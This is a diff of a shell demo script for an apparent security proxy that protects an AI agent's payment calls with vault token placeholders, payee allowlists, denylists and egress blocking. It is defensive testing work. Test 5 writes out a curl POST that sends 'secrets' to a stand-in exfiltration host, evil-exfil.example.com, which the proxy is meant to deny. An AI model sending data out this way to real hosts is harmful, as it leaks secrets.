@@ -19,41 +19,40 @@ fi
 export HTTPS_PROXY="${PROXY_URL}"
 export SSL_CERT_FILE="${CA_CERT}"
 
-echo "==> 1. Auto-allowed \$50 transfer to allowlisted vendor (zero real secret in agent)"
-curl -sS -i --cacert "${CA_CERT}" \
+call_api() {
+  local label="$1"
+  shift
+  echo "==> ${label}"
+  # curl exits 0 for 4xx/5xx unless -f is passed, so network/TLS errors still fail loudly.
+  curl -sS -i --max-time 360 --cacert "${CA_CERT}" "$@"
+  echo -e "\n"
+}
+
+call_api "1. Auto-allowed \$50 transfer to allowlisted vendor (zero real secret in agent)" \
   -X POST "${BANK_URL}" \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer {{VAULT:BANK_H2H_TOKEN}}" \
-  -d '{"to":"vendor_acme","amount":50,"currency":"USD"}' || true
-echo -e "\n"
+  -d '{"to":"vendor_acme","amount":"50.00","currency":"USD"}'
 
-echo "==> 2. Blocked attack: \$9,999,999 to attacker_666 (hard fuse blown -> 403)"
-curl -sS -i --cacert "${CA_CERT}" \
+call_api "2. Blocked attack: \$9,999,999 to denylisted attacker_666 (403 PAYEE_DENIED)" \
   -X POST "${BANK_URL}" \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer {{VAULT:BANK_H2H_TOKEN}}" \
-  -d '{"to":"attacker_666","amount":9999999,"currency":"USD"}' || true
-echo -e "\n"
+  -d '{"to":"attacker_666","amount":"9999999","currency":"USD"}'
 
-echo "==> 3. Escalated \$250 transfer to unlisted payee (pauses in hold mode or returns 428 in async mode)"
-curl -sS -i --cacert "${CA_CERT}" \
+call_api "3. Escalated \$250 transfer to unlisted payee contractor_new (hold mode pauses; async mode returns 428)" \
   -X POST "${BANK_URL}" \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer {{VAULT:BANK_H2H_TOKEN}}" \
-  -d '{"to":"vendor_new_contractor","amount":250,"currency":"USD"}' || true
-echo -e "\n"
+  -d '{"to":"contractor_new","amount":"250.00","currency":"USD"}'
 
-echo "==> 4. Stripe form-encoded \$30.00 refund (amount=3000 cents)"
-curl -sS -i --cacert "${CA_CERT}" \
+call_api "4. Stripe form-encoded \$30.00 refund (amount=3000 minor units)" \
   -X POST "${STRIPE_URL}" \
   -H "Content-Type: application/x-www-form-urlencoded" \
   -H "Authorization: Bearer {{VAULT:STRIPE_LIVE_KEY}}" \
-  --data "charge=ch_demo_123&amount=3000" || true
-echo -e "\n"
+  --data "charge=ch_demo_123&amount=3000"
 
-echo "==> 5. Exfiltration attempt to unlisted host (fail-closed -> 403 EGRESS_DENIED)"
-curl -sS -i --cacert "${CA_CERT}" \
+call_api "5. Exfiltration attempt to unlisted host (fail-closed -> 403 EGRESS_DENIED)" \
   -X POST "https://evil-exfil.example.com/steal" \
   -H "Content-Type: application/json" \
-  -d '{"dump":"secrets"}' || true
-echo ""
+  -d '{"dump":"secrets"}'
